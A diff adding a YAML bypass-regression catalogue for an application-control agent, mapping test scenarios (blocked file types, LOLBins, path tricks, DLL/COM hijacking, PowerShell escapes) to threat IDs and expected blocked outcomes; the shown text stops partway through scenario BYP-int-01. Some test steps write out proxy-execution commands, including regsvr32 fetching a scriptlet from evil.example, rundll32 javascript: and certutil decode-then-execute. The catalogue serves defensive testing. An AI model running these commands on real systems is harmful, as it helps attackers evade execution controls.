@@ -1,0 +1,1205 @@
+# Palisade Security Testing Programme & Bypass Regression Catalogue (#230).
+#
+# Every scenario is linked to one or more threat IDs from docs/security/threat-model.md (#219).
+# Scenarios whose pre-execution enforcement requires the optional kernel minifilter or kernel
+# callbacks are tagged `requires_driver: true` with `tracking_issues` referencing #110/#111.
+# Pure-Rust / user-mode scenarios with a `pure_rust_check` key are executed directly by
+# `crates/palisade-agent/tests/bypass_suite.rs` in CI.
+
+schema_version: 1
+scenarios:
+  # ---------------------------------------------------------------------------
+  # 1. Essential Eight file types from user-writable locations (ISM-1657/1870/1871)
+  # ---------------------------------------------------------------------------
+  - id: BYP-e8-01
+    title: Unapproved .exe launched from %USERPROFILE%
+    category: e8_file_types
+    threat_ids: [T-engine-10]
+    technique: T1204.002
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker payload at %USERPROFILE%\\probe.exe and launch as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { file_type: exe } }
+
+  - id: BYP-e8-02
+    title: Unapproved .com executable launched from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-engine-10]
+    technique: T1204.002
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker payload at %TEMP%\\probe.com and launch as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { file_type: com } }
+
+  - id: BYP-e8-03
+    title: Unapproved .dll loaded via LoadLibrary and rundll32 from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-native-08]
+    technique: T1218.011
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker DLL at %TEMP%\\probe.dll and invoke via rundll32 and LoadLibrary"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { file_type: dll } }
+
+  - id: BYP-e8-04
+    title: Unapproved .ocx control loaded from %WINDIR%\\Temp
+    category: e8_file_types
+    threat_ids: [T-native-08]
+    technique: T1218.010
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker OCX at %WINDIR%\\Temp\\probe.ocx and register/load as pal-std"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { file_type: ocx } }
+
+  - id: BYP-e8-05
+    title: Unapproved .ps1 script executed from Downloads
+    category: e8_file_types
+    threat_ids: [T-script-06]
+    technique: T1059.001
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .ps1 in %USERPROFILE%\\Downloads and execute via PowerShell"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: ps1 } }
+
+  - id: BYP-e8-06
+    title: Unapproved .bat script executed from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-native-06]
+    technique: T1059.003
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .bat in %TEMP% and invoke through cmd.exe"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: bat } }
+
+  - id: BYP-e8-07
+    title: Unapproved .cmd script executed from %USERPROFILE%
+    category: e8_file_types
+    threat_ids: [T-native-06]
+    technique: T1059.003
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .cmd in %USERPROFILE% and execute as pal-std"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: cmd } }
+
+  - id: BYP-e8-08
+    title: Unapproved .vbs script executed via wscript from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-native-07]
+    technique: T1059.005
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .vbs in %TEMP% and run via wscript.exe"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: vbs } }
+
+  - id: BYP-e8-09
+    title: Unapproved .js script executed via cscript from Downloads
+    category: e8_file_types
+    threat_ids: [T-native-07]
+    technique: T1059.007
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .js in Downloads and run via cscript.exe"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: js } }
+
+  - id: BYP-e8-10
+    title: Unapproved .wsf script executed from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-native-07]
+    technique: T1059.005
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign marker .wsf in %TEMP% and run via wscript.exe"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { file_type: wsf } }
+
+  - id: BYP-e8-11
+    title: Unapproved .msi installer executed from Downloads
+    category: e8_file_types
+    threat_ids: [T-script-08]
+    technique: T1218.007
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .msi in Downloads and invoke msiexec /i"]
+    expected: { outcome: blocked, event_type: installer.blocked, fields: { file_type: msi } }
+
+  - id: BYP-e8-12
+    title: Unapproved .msp patch applied from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-script-08]
+    technique: T1218.007
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .msp in %TEMP% and invoke msiexec /p"]
+    expected: { outcome: blocked, event_type: installer.blocked, fields: { file_type: msp } }
+
+  - id: BYP-e8-13
+    title: Unapproved .mst transform applied from %TEMP%
+    category: e8_file_types
+    threat_ids: [T-script-08]
+    technique: T1218.007
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .mst in %TEMP% and pass TRANSFORMS= to msiexec"]
+    expected: { outcome: blocked, event_type: installer.blocked, fields: { file_type: mst } }
+
+  - id: BYP-e8-14
+    title: Unapproved .chm compiled help opened from removable media
+    category: e8_file_types
+    threat_ids: [T-native-06]
+    technique: T1218.001
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .chm on removable volume and open via hh.exe"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { file_type: chm } }
+
+  - id: BYP-e8-15
+    title: Unapproved .hta HTML application launched from UNC share
+    category: e8_file_types
+    threat_ids: [T-native-07]
+    technique: T1218.005
+    requires_driver: false
+    pure_rust_check: e8_all_16_types_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .hta on UNC share and launch via mshta.exe"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { file_type: hta } }
+
+  - id: BYP-e8-16
+    title: Unapproved .cpl control panel applet opened from user folder
+    category: e8_file_types
+    threat_ids: [T-native-08]
+    technique: T1218.002
+    requires_driver: false
+    pure_rust_check: proxy_control_exe_cpl
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Stage benign .cpl in %USERPROFILE% and launch via control.exe and rundll32 shell32.dll,Control_RunDLL"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { file_type: cpl } }
+
+  # ---------------------------------------------------------------------------
+  # 2. Writable-path discovery (AT-03, ISM-1392 / ISM-1746)
+  # ---------------------------------------------------------------------------
+  - id: BYP-path-01
+    title: Path allow rule over folder with user-writable descendant rejected
+    category: writable_paths
+    threat_ids: [T-engine-10]
+    technique: T1574
+    requires_driver: false
+    pure_rust_check: writable_path_denied
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt execution from user-writable folder under %WINDIR%"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { user_writable: true } }
+
+  - id: BYP-path-02
+    title: Execution from built-in writable subfolders (%WINDIR%\\Temp, Tasks, spool\\drivers\\color)
+    category: writable_paths
+    threat_ids: [T-engine-10]
+    technique: T1574
+    requires_driver: false
+    pure_rust_check: writable_path_denied
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Drop benign test exe in %WINDIR%\\Temp, %WINDIR%\\Tasks, and %WINDIR%\\System32\\spool\\drivers\\color and run"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { user_writable: true } }
+
+  - id: BYP-path-03
+    title: Non-admin owned file inside allowed path fails owner-trust check
+    category: writable_paths
+    threat_ids: [T-engine-11]
+    technique: T1222
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: owner-trust-enforce, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Copy payload as standard user into folder where path+owner rule requires admin owner"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { owner_trusted: false } }
+
+  # ---------------------------------------------------------------------------
+  # 3. LOLBins (AT-01, ISM-1544)
+  # ---------------------------------------------------------------------------
+  - id: BYP-lol-01
+    title: mshta executing inline script or HTA
+    category: lolbins
+    threat_ids: [T-native-07, T-native-06]
+    technique: T1218.005
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run mshta.exe javascript:close() as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: recommended } }
+
+  - id: BYP-lol-02
+    title: msbuild executing inline C# task project
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1127.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke msbuild.exe against benign inline-task XML fixture as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: recommended } }
+
+  - id: BYP-lol-03
+    title: installutil executing assembly uninstall helper
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1218.004
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke InstallUtil.exe /logfile= /U fixture.dll as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: recommended } }
+
+  - id: BYP-lol-04
+    title: regsvr32 fetching remote scriptlet via scrobj.dll
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1218.010
+    requires_driver: false
+    pure_rust_check: proxy_regsvr32_remote_scriptlet
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run regsvr32 /s /n /u /i:https://evil.example/probe.sct scrobj.dll"]
+    expected: { outcome: blocked, event_type: proxy.blocked, fields: { alert_tag: regsvr32_remote_scriptlet } }
+
+  - id: BYP-lol-05
+    title: rundll32 javascript protocol and non-DLL export execution
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1218.011
+    requires_driver: false
+    pure_rust_check: proxy_rundll32_js_and_renamed
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke rundll32 javascript: and rundll32 evil.txt,Entry"]
+    expected: { outcome: blocked, event_type: proxy.blocked, fields: { alert_tag: rundll32_script_protocol } }
+
+  - id: BYP-lol-06
+    title: cscript/wscript executing user-writable script
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1059.005
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run cscript //E:jscript %TEMP%\\probe.txt"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { host: cscript } }
+
+  - id: BYP-lol-07
+    title: wmic executing XSL stylesheet script
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1047
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run wmic os get /format:probe.xsl as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: lolbin_hardening } }
+
+  - id: BYP-lol-08
+    title: certutil decode-then-execute payload from user-writable path
+    category: lolbins
+    threat_ids: [T-native-07, T-engine-10]
+    technique: T1140
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run certutil -decode payload.b64 %TEMP%\\out.exe and attempt execution"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: lolbin_hardening } }
+
+  - id: BYP-lol-09
+    title: Additional proxy binaries (csi, fsi, addinprocess, ClickOnce, old signed tools)
+    category: lolbins
+    threat_ids: [T-native-07]
+    technique: T1218
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt launch of recommended-blocklist proxy binaries as pal-std"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { blocklist: recommended } }
+
+  # ---------------------------------------------------------------------------
+  # 4. File-system tricks & modify-after-allow (AT-04, AT-05)
+  # ---------------------------------------------------------------------------
+  - id: BYP-fs-01
+    title: Rename untrusted binary to an allowed file name
+    category: filesystem_tricks
+    threat_ids: [T-engine-01]
+    technique: T1036.003
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Copy untrusted payload as %TEMP%\\notepad.exe and run"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { renamed: true } }
+
+  - id: BYP-fs-02
+    title: Hard link from writable folder to an allowed binary
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Create NTFS hard link in %TEMP% pointing to allowed binary and launch"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { path_resolved: true } }
+
+  - id: BYP-fs-03
+    title: Junction or symlink redirection of an allowed folder
+    category: filesystem_tricks
+    threat_ids: [T-agent-13]
+    technique: T1036
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Create directory junction pointing to attacker folder and run payload through it"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { reparse_resolved: true } }
+
+  - id: BYP-fs-04
+    title: Execution from NTFS Alternate Data Stream (file.txt:x.exe)
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1564.004
+    requires_driver: true
+    tracking_issues: ["#110"]
+    pure_rust_check: fs_ads_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Write benign PE into C:\\Temp\\notes.txt:payload.exe and execute via wmic process call create"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { is_ads: true } }
+
+  - id: BYP-fs-05
+    title: 8.3 short-name path traversal against path rule
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: false
+    pure_rust_check: fs_short_name_fail_closed
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke payload using unexpanded 8.3 short name C:\\PROGRA~1\\..."]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { short_name_unexpanded: true } }
+
+  - id: BYP-fs-06
+    title: Case variation path evasion
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: false
+    pure_rust_check: fs_case_folding_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke blocked binary using mixed upper/lower case path"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { case_folded: true } }
+
+  - id: BYP-fs-07
+    title: Trailing dot and space path normalisation evasion
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: false
+    pure_rust_check: fs_trailing_dot_space_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Reference target path with trailing dots and spaces (cmd.exe. )"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { canonical_matched: true } }
+
+  - id: BYP-fs-08
+    title: Extended-length \\?\GLOBALROOT and NT device path evasion
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: false
+    pure_rust_check: fs_device_and_globalroot_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke payload via \\\\?\\GLOBALROOT\\Device\\HarddiskVolume3\\..."]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { canonical_matched: true } }
+
+  - id: BYP-fs-09
+    title: Mapped drive versus UNC share path mismatch
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1021.002
+    requires_driver: false
+    pure_rust_check: fs_unc_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run payload via mapped network drive letter against UNC deny rule"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { is_unc: true } }
+
+  - id: BYP-fs-10
+    title: Volume GUID path and mount-point evasion
+    category: filesystem_tricks
+    threat_ids: [T-engine-04]
+    technique: T1036
+    requires_driver: false
+    pure_rust_check: fs_volume_guid_normalization
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke payload using \\\\?\\Volume{GUID}\\path\\probe.exe"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { volume_guid_resolved: true } }
+
+  - id: BYP-fs-11
+    title: Modify-after-allow in-place overwrite invalidates verdict/hash cache
+    category: modify_after_allow
+    threat_ids: [T-cache-06]
+    technique: T1554
+    requires_driver: false
+    pure_rust_check: bootcache_usn_invalidation_and_tamper
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Overwrite allowed file bytes in place (advancing USN/mtime) and re-execute"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { cache_invalidated: true } }
+
+  - id: BYP-fs-12
+    title: Copy executable to non-executable extension (.txt/.jpg) detected by PE header
+    category: filesystem_tricks
+    threat_ids: [T-engine-01]
+    technique: T1036.008
+    requires_driver: false
+    pure_rust_check: proxy_rundll32_js_and_renamed
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Copy unapproved PE DLL to evil.txt and load via rundll32 evil.txt,Entry"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { content_detected: pe } }
+
+  # ---------------------------------------------------------------------------
+  # 5. TOCTOU races (AT-05)
+  # ---------------------------------------------------------------------------
+  - id: BYP-toctou-01
+    title: Oplock file-swap race between hash check and image section mapping
+    category: toctou
+    threat_ids: [T-driver-09]
+    technique: T1036
+    requires_driver: true
+    tracking_issues: ["#110", "#111"]
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Hold FSCTL_REQUEST_OPLOCK to pause hash read and swap file bytes before section creation"]
+    expected: { outcome: blocked, event_type: exec.blocked, fields: { unstable_file: true } }
+
+  - id: BYP-toctou-02
+    title: Policy bundle swap between signature check and decode
+    category: toctou
+    threat_ids: [T-cache-04]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: strong, user_type: admin, mode: enforce }
+    steps: ["Race active bundle file on disk during agent load; verify private-copy verify-then-parse holds"]
+    expected: { outcome: blocked, event_type: policy.verify_failed, fields: { private_copy: true } }
+
+  # ---------------------------------------------------------------------------
+  # 6. DLL hijacking & side-loading (AT-02, #104)
+  # ---------------------------------------------------------------------------
+  - id: BYP-dll-01
+    title: DLL side-loading beside an approved signed EXE copied to a writable folder
+    category: dll_hijack
+    threat_ids: [T-native-08]
+    technique: T1574.002
+    requires_driver: false
+    pure_rust_check: dll_sideloading_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Copy signed host EXE into %TEMP% with attacker-supplied DLL beside it and run"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { reason: implicit_deny } }
+
+  - id: BYP-dll-02
+    title: Unapproved DLL mapped by allowed host blocked by DLL enforcement
+    category: dll_hijack
+    threat_ids: [T-native-08]
+    technique: T1574.001
+    requires_driver: false
+    pure_rust_check: dll_host_scoped_rule
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt to load host-A-only DLL inside host B"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { host_scoped: true } }
+
+  - id: BYP-dll-03
+    title: DLL search-order hijack shadowing System32 KnownDLL from app/CWD directory
+    category: dll_hijack
+    threat_ids: [T-native-08]
+    technique: T1574.001
+    requires_driver: false
+    pure_rust_check: dll_search_order_hijack
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Place version.dll in application/working directory and trigger load"]
+    expected: { outcome: blocked, event_type: library.search_order_hijack, fields: { shadowed: version.dll } }
+
+  - id: BYP-dll-04
+    title: Elevated process loading user-writable DLL blocked by ACL hijack guard
+    category: dll_hijack
+    threat_ids: [T-native-08, T-engine-10]
+    technique: T1574.001
+    requires_driver: false
+    pure_rust_check: dll_elevated_hijack_guard
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: admin, mode: enforce }
+    steps: ["Elevated host attempts to load signed DLL located in user-writable directory"]
+    expected: { outcome: blocked, event_type: library.blocked, fields: { reason: elevated_hijack_blocked } }
+
+  # ---------------------------------------------------------------------------
+  # 7. COM hijacking & Packaged apps (#106, #107)
+  # ---------------------------------------------------------------------------
+  - id: BYP-com-01
+    title: Per-user HKCU CLSID registration shadowing HKLM machine COM server
+    category: com_hijack
+    threat_ids: [T-script-06]
+    technique: T1546.015
+    requires_driver: false
+    pure_rust_check: com_hkcu_shadow_detected
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Register HKCU\\Software\\Classes\\CLSID\\{...}\\InprocServer32 shadowing an HKLM CLSID"]
+    expected: { outcome: audited, event_type: com.hijack_detected, fields: { hive: hkcu } }
+
+  - id: BYP-com-02
+    title: Non-allowlisted COM CLSID activation in scripting host blocked
+    category: com_hijack
+    threat_ids: [T-script-06]
+    technique: T1559.001
+    requires_driver: false
+    pure_rust_check: com_clsid_allowlist
+    notes: "Pure-Rust evaluator and ETW InprocServer32 audit attribution verified here; live pre-activation blocking pending native CI COM allowlist integration (#107)."
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Instantiate non-allowlisted CLSID via New-Object -ComObject / CreateObject"]
+    expected: { outcome: blocked, event_type: com.blocked, fields: { provider: script_host } }
+
+  - id: BYP-pkg-01
+    title: Developer-signed or loose-folder MSIX/AppX sideloading blocked
+    category: packaged_apps
+    threat_ids: [T-native-06]
+    technique: T1204.002
+    requires_driver: false
+    pure_rust_check: packaged_developer_sideload_blocked
+    notes: "Pure-Rust PackagedEvaluator verified here; live MSIX/AppX install/launch blocking pending OS-native Code Integrity and AppX deployment integration (#106)."
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt Add-AppxPackage with Developer signature kind or loose folder registration"]
+    expected: { outcome: blocked, event_type: packaged.blocked, fields: { reason: developer_sideloading_blocked } }
+
+  - id: BYP-pkg-02
+    title: App execution alias targeting non-packaged executable in WindowsApps rejected
+    category: packaged_apps
+    threat_ids: [T-native-06]
+    technique: T1546
+    requires_driver: false
+    pure_rust_check: packaged_alias_hijack_blocked
+    notes: "Pure-Rust AppExecLink alias verification tested here; live launch boundary blocking pending OS-native Code Integrity / AppX integration (#106)."
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Resolve tampered AppExecLink reparse point whose target escapes installed package folder"]
+    expected: { outcome: blocked, event_type: packaged.blocked, fields: { alias_error: target_mismatch } }
+
+  # ---------------------------------------------------------------------------
+  # 8. PowerShell, .NET reflection & Interpreters (AT-18, #109)
+  # ---------------------------------------------------------------------------
+  - id: BYP-ps-01
+    title: PowerShell version 2 downgrade attempt
+    category: powershell
+    threat_ids: [T-script-06]
+    technique: T1562.010
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Execute powershell.exe -Version 2 -Command '$PSVersionTable' as pal-std"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { reason: ps_v2_downgrade } }
+
+  - id: BYP-ps-02
+    title: Untrusted PowerShell session enters ConstrainedLanguage mode
+    category: powershell
+    threat_ids: [T-script-06]
+    technique: T1059.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Check $ExecutionContext.SessionState.LanguageMode as pal-std"]
+    expected: { outcome: audited, event_type: script.constrained, fields: { language_mode: ConstrainedLanguage } }
+
+  - id: BYP-ps-03
+    title: ConstrainedLanguage escape via Add-Type and COM objects
+    category: powershell
+    threat_ids: [T-script-06, T-native-06]
+    technique: T1059.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt Add-Type -TypeDefinition and disallowed New-Object -ComObject in CLM"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { escape_attempt: true } }
+
+  - id: BYP-ps-04
+    title: Unenlightened script host and legacy script-probe temp file abuse
+    category: powershell
+    threat_ids: [T-native-06]
+    technique: T1059
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt execution through unenlightened script host or __PSScriptPolicyTest probe file"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { unenlightened_host: true } }
+
+  - id: BYP-ps-05
+    title: .NET reflective Assembly.Load(byte[]) and all 9 reflection methods blocked
+    category: dotnet_reflection
+    threat_ids: [T-script-07]
+    technique: T1620
+    requires_driver: false
+    pure_rust_check: dotnet_all_nine_reflection_blocked
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Invoke Assembly.Load(byte[]) and the 8 companion reflection loaders from PowerShell and standalone host"]
+    expected: { outcome: blocked, event_type: dotnet.reflective_load, fields: { amsi_detected: true } }
+
+  - id: BYP-ps-06
+    title: PowerShell -ExecutionPolicy Bypass and -EncodedCommand do not bypass control
+    category: powershell
+    threat_ids: [T-script-08]
+    technique: T1059.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Run powershell -ExecutionPolicy Bypass -EncodedCommand <base64-marker>"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { encoded_command: true } }
+
+  - id: BYP-ps-07
+    title: Script with tampered or untrusted Authenticode signature block rejected
+    category: powershell
+    threat_ids: [T-script-01]
+    technique: T1553.002
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Modify one byte of a signed .ps1 script and attempt execution"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { signature_valid: false } }
+
+  - id: BYP-ps-08
+    title: Script file modified between check and host read caught by AMSI/deny-write handle
+    category: powershell
+    threat_ids: [T-script-02]
+    technique: T1059.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Attempt to mutate script content between inspection and execution"]
+    expected: { outcome: blocked, event_type: script.blocked, fields: { amsi_checked: true } }
+
+  - id: BYP-ps-09
+    title: Script block and command-line telemetry recorded for interpreter activity
+    category: powershell
+    threat_ids: [T-script-03]
+    technique: T1059.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Execute benign allowed script and verify script-block and command-line telemetry event"]
+    expected: { outcome: audited, event_type: script.telemetry, fields: { has_cmdline: true } }
+
+  - id: BYP-ps-10
+    title: Oversized AMSI buffer hits bounded timeout/size policy without stalling host
+    category: powershell
+    threat_ids: [T-script-05]
+    technique: T1562.001
+    requires_driver: false
+    preconditions: { policy_fixture: e8-strict, tamper_level: moderate, user_type: standard, mode: enforce }
+    steps: ["Submit oversized synthetic buffer to AMSI provider and verify bounded latency + fail policy"]
+    expected: { outcome: blocked, event_type: amsi.limit_exceeded, fields: { bounded: true } }
+
+  - id: BYP-int-01
+    title: User-installed Python/Node interpreter and argument rules enforced
+    category: interpreters
+    threat_ids: [T-script-08]
+    technique: T1059.006
+    requires_driver: false
